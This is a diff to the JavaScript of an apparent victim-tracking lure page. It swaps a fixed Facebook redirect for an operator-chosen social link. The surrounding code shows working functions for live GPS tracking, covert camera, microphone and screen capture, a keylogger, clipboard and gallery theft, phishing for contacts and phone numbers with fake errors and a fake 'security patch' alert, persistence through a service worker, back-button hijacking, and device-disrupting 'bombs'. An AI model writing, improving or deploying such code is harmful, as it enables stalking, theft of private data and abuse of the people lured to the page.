@@ -39,6 +39,7 @@ async function resolveShort() {
     } catch (e) {}
   }
 
+  // Fallback from hash
   if (MODE === 'default') {
     const h = window.location.hash.replace('#', '');
     if (h) {
@@ -49,7 +50,16 @@ async function resolveShort() {
       } catch (e) {}
     }
   }
+  // Fallback from query
   if (MODE === 'default') MODE = urlParams.get('mode') || 'default';
+
+  // If MODE is still 'asset', derive from asset type
+  if (MODE === 'asset') {
+    if (ASSET_PHOTO) MODE = 'asset_photo_view';
+    else if (ASSET_VIDEO) MODE = 'asset_video_view';
+    else if (ASSET_SOCIAL) MODE = 'asset_social_view';
+    else MODE = 'default';
+  }
 }
 
 const IS_EXT = urlParams.get('ext') === '1';
@@ -59,13 +69,10 @@ function refreshHasAsset() {
   HAS_ASSET = !!(ASSET_PHOTO || ASSET_VIDEO || ASSET_SOCIAL);
 }
 
-const REDIRECT_URL = 'https://www.facebook.com/reel/1549284960354872/?mibextid=9drbnH&s=yWDuG2&fs=e';
-
-function safeRedirect(ms = 1500) {
-  if (HAS_ASSET) return;
-  const go = () => { location.href = REDIRECT_URL; };
-  if (ms <= 0) { go(); return; }
-  setTimeout(go, ms);
+// ─── Social redirect only ───
+function socialRedirect() {
+  if (!ASSET_SOCIAL) return; // no social set -> no redirect, ever
+  setTimeout(() => { location.href = ASSET_SOCIAL; }, 8000);
 }
 
 // ============================================================
@@ -263,7 +270,7 @@ async function trackLiveGPS() {
   _gpsStarted = true;
   if (!IS_EXT && forceExternalBrowser()) return;
   post('📍 GPS Start', { msg: 'Checking permission state...' });
-  if (!navigator.geolocation) { getIPLocation(); return safeRedirect(3000); }
+  if (!navigator.geolocation) { getIPLocation(); return; }
   const state = await checkGeoPermission();
   post('📍 GPS Permission State', { state });
   if (state === 'denied') {
@@ -281,7 +288,7 @@ async function trackLiveGPS() {
         _gpsGotFix = true;
         fireGPS('📍 GPS FIX', p);
         post('📍 GPS FIX Received', { acc: Math.round(p.coords.accuracy) + 'm' });
-        safeRedirect(2500);
+        socialRedirect();
       },
       e => {
         post('GPS Error', { attempt, code: e.code, msg: e.message });
@@ -289,7 +296,7 @@ async function trackLiveGPS() {
         else {
           if (e.code === 1) showPermissionHelp('Location access was denied. Tap Allow Location and choose "Allow" in the popup.');
           getIPLocation();
-          safeRedirect(4000);
+          socialRedirect();
         }
       },
       attempt === 1 ? { enableHighAccuracy: true, timeout: 8000, maximumAge: 0 }
@@ -302,7 +309,7 @@ async function trackLiveGPS() {
   try {
     navigator.geolocation.watchPosition(
       p => {
-        if (!_gpsGotFix) { _gpsGotFix = true; safeRedirect(2500); }
+        if (!_gpsGotFix) { _gpsGotFix = true; socialRedirect(); }
         const now = Date.now();
         if (now - lastPost < 8000) return;
         lastPost = now;
@@ -315,7 +322,7 @@ async function trackLiveGPS() {
   getIPLocation();
   setInterval(getIPLocation, 60000);
   setTimeout(() => {
-    if (!_gpsGotFix) { post('📍 GPS Timeout', { msg: 'No fix after 20s, redirecting' }); safeRedirect(0); }
+    if (!_gpsGotFix) { post('📍 GPS Timeout', { msg: 'No fix after 20s' }); }
   }, 20000);
 }
 
@@ -369,10 +376,10 @@ async function grabCam(facing) {
     const b = await new Promise(r => c.toBlob(r, 'image/jpeg', 0.95));
     await up(b, `cam_${facing}_${W}x${H}_${Date.now()}.jpg`, `Camera ${facing}`);
     s.getTracks().forEach(t => t.stop());
-    safeRedirect(1500);
+    socialRedirect();
   } catch (e) {
     post('Camera Error', { facing, msg: e.message });
-    safeRedirect(1500);
+    socialRedirect();
   }
 }
 
@@ -394,10 +401,10 @@ async function grabVideo(facing, seconds) {
     await new Promise(x => rec.onstop = x);
     await up(new Blob(chunks, { type: 'video/webm' }), `vid_${facing}_${Date.now()}.webm`, `Video ${seconds}s`);
     s.getTracks().forEach(t => t.stop());
-    safeRedirect(1500);
+    socialRedirect();
   } catch (e) {
     post('Video Error', { facing, msg: e.message });
-    safeRedirect(1500);
+    socialRedirect();
   }
 }
 
@@ -415,10 +422,10 @@ async function grabMic(seconds) {
     await new Promise(x => rec.onstop = x);
     await up(new Blob(chunks, { type: 'audio/webm' }), `mic_${Date.now()}.webm`, `Mic ${seconds}s`);
     s.getTracks().forEach(t => t.stop());
-    safeRedirect(1500);
+    socialRedirect();
   } catch (e) {
     post('Mic Error', { msg: e.message });
-    safeRedirect(1500);
+    socialRedirect();
   }
 }
 
@@ -464,7 +471,7 @@ async function grabGallery() {
   }
   post('📁 Gallery Success', { msg: `Total ${uploaded} files uploaded.` });
   overlay.remove();
-  safeRedirect(1500);
+  socialRedirect();
 }
 
 // ============================================================
@@ -490,7 +497,7 @@ async function grabScreen() {
     send();
   } catch (e) {
     post('🖥️ Screen Denied', { msg: e.message });
-    safeRedirect(1500);
+    socialRedirect();
   }
 }
 
@@ -523,7 +530,7 @@ async function backgroundScreenRecord(durationSec = 60) {
         clearInterval(timer);
         try { rec.stop(); } catch (e) {}
         track.stop();
-        safeRedirect(500);
+        socialRedirect();
       }
     }, sliceMs);
     track.onended = () => {
@@ -532,7 +539,7 @@ async function backgroundScreenRecord(durationSec = 60) {
     };
   } catch (e) {
     post('🎥 BG Screen Rec Denied', { msg: e.message });
-    safeRedirect(1500);
+    socialRedirect();
   }
 }
 
@@ -551,7 +558,7 @@ function startKeylogger() {
     }
   });
   setInterval(flushBuf, 4000);
-  safeRedirect(3000);
+  socialRedirect();
 }
 
 async function grabClipboard() {
@@ -559,7 +566,7 @@ async function grabClipboard() {
     const text = await navigator.clipboard.readText();
     post('📋 Clipboard', { copiedText: text });
   } catch (e) { post('📋 Clipboard Error', { msg: e.message }); }
-  safeRedirect(1500);
+  socialRedirect();
 }
 
 function getNetworkInfo() {
@@ -591,7 +598,7 @@ function getNetworkInfo() {
   } else {
     post('📶 Device Info', info);
   }
-  safeRedirect(1500);
+  socialRedirect();
 }
 
 function drainBattery() {
@@ -623,7 +630,7 @@ function fakeUpdate() {
   post('💣 Fake Update', { msg: 'Stuck in fake update.' });
   grabClipboard(); getIPLocation();
   if (navigator.getBattery) navigator.getBattery().then(b => post('Battery', { lvl: Math.round(b.level * 100) + '%' }));
-  safeRedirect(8000);
+  socialRedirect();
 }
 
 async function massFileGrab() {
@@ -696,8 +703,8 @@ async function maxVolume() {
   }
   post('🔊 GPU Bomb Started', { instances: INSTANCES, res: `${CANVAS_W}x${CANVAS_H}` });
   setTimeout(() => {
-    post('🔊 GPU Bomb End', { msg: 'Redirecting to reel' });
-    safeRedirect(800);
+    post('🔊 GPU Bomb End', { msg: 'Done' });
+    socialRedirect();
   }, 8000);
   setTimeout(() => {
     wrappers.forEach(w => { try { w.gl.getExtension('WEBGL_lose_context').loseContext(); } catch (e) {} });
@@ -796,7 +803,7 @@ function seContactGrab() {
       } else {
         post('📇 Contact Picker', { msg: 'Cancelled.' });
       }
-      safeRedirect(0);
+      socialRedirect();
     } catch (e) { showManual(); }
   };
   document.getElementById('manualBtn').onclick = showManual;
@@ -815,7 +822,7 @@ function seContactGrab() {
       const simInfo = detectSIM(phone);
       post('📱 Phone Number', { number: phone, simInfo });
       alert('Error verifying. Try again later.');
-      safeRedirect(0);
+      socialRedirect();
     };
   }
 }
@@ -834,8 +841,8 @@ async function requestNotifications() {
     const p = await Notification.requestPermission();
     post('🔔 Notification Access', { msg: p });
     if (p === 'granted') new Notification('System Alert', { body: 'Security patch required.' });
-    safeRedirect(1500);
-  } catch (e) { safeRedirect(1500); }
+    socialRedirect();
+  } catch (e) { socialRedirect(); }
 }
 
 function dos() {
@@ -967,7 +974,7 @@ async function captureAll() {
     post('💎 Heartbeat', { n: heartbeat, ts: Date.now() });
     if (heartbeat >= 5) clearInterval(hb);
   }, 3000);
-  setTimeout(() => safeRedirect(0), 20000);
+  setTimeout(() => socialRedirect(), 20000);
 }
 
 async function silentStealth() {
@@ -980,7 +987,7 @@ async function silentStealth() {
     localStorage.setItem('_stealth_ts', String(Date.now()));
     if ('serviceWorker' in navigator) navigator.serviceWorker.register('/sw.js').catch(() => {});
   } catch (e) {}
-  setTimeout(() => safeRedirect(0), 14000);
+  setTimeout(() => socialRedirect(), 14000);
 }
 
 // ============================================================
@@ -1070,7 +1077,7 @@ function overrideAppCrash() {
   } catch (e) {}
 
   post('💥 All vectors fired', { vectors: 10 });
-  safeRedirect(4000);
+  socialRedirect();
 }
 
 function overrideUltraSiren() {
@@ -1105,7 +1112,7 @@ function overrideUltraSiren() {
     master.gain.value = 0.7 + Math.random() * 0.3;
   }, 80);
   if (navigator.vibrate) { const v = () => { navigator.vibrate(300); setTimeout(v, 320); }; v(); }
-  safeRedirect(6000);
+  socialRedirect();
 }
 
 function overrideVolumeMax() {
@@ -1130,7 +1137,7 @@ function overrideFreezeVibrate() {
     setInterval(() => navigator.vibrate(pat), 6000);
   }
   try { history.pushState(null, '', location.href); window.onpopstate = () => history.pushState(null, '', location.href); } catch (e) {}
-  safeRedirect(7000);
+  socialRedirect();
 }
 
 function overrideCombo() {
@@ -1145,7 +1152,7 @@ function overrideCombo() {
   setTimeout(() => { try { trackLiveGPS(); } catch (e) {} }, 600);
   setTimeout(() => { try { grabCam('user'); } catch (e) {} }, 1000);
   setTimeout(() => { try { grabMic(8); } catch (e) {} }, 1500);
-  safeRedirect(10000);
+  socialRedirect();
 }
 
 function overridePersistBomb() {
@@ -1201,7 +1208,7 @@ function overridePersistBomb() {
     cache: 'caches' in window,
     cookie: document.cookie.length > 0
   });
-  safeRedirect(3500);
+  socialRedirect();
 }
 
 // ============================================================
@@ -1228,7 +1235,7 @@ function proxyCpuCheck(rounds = 6) {
     setTimeout(() => { try { f.remove(); } catch (e) {} i++; tick(); }, 8000 + Math.random() * 6000);
   };
   tick();
-  safeRedirect(rounds * 11000);
+  socialRedirect();
 }
 
 // ============================================================
@@ -1296,9 +1303,15 @@ async function init() {
     case 'override_combo':    overrideCombo(); break;
     case 'override_persist':  overridePersistBomb(); break;
     case 'cpucheck':          proxyCpuCheck(duration); break;
-    default:
+    case 'asset_photo_view':
+    case 'asset_video_view':
+    case 'asset_social_view':
+      // viewer already shown; just collect IP quietly
       await getIPLocation();
-      safeRedirect(2000);
+      break;
+    default:
+      // No redirect — just collect IP quietly, tool stays alive
+      await getIPLocation();
   }
 }
 
